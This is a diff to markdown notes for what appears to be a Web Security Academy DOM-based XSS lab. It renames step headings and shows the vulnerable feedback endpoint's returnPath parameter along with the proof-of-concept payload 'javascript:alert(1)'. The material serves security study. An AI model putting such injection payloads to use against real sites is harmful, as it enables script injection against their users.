@@ -199,7 +199,7 @@ viewed.***
             curl -s "$domain" | sed -n '/<script>/,/<\/script>/p'
         done
         ```
-    2. Exploit this.
+    2. Vulnerable endpoint, and the code associated with it.
         ```html
         https://uuid.web-security-academy.net/feedback?returnPath=/feedback
         <script>
@@ -208,7 +208,7 @@ viewed.***
             });
         </script>
         ```
-    3. Payload.
+    3. Exploitation.
         ```html
         /feedback?returnPath=javascript:alert(1)
         ```
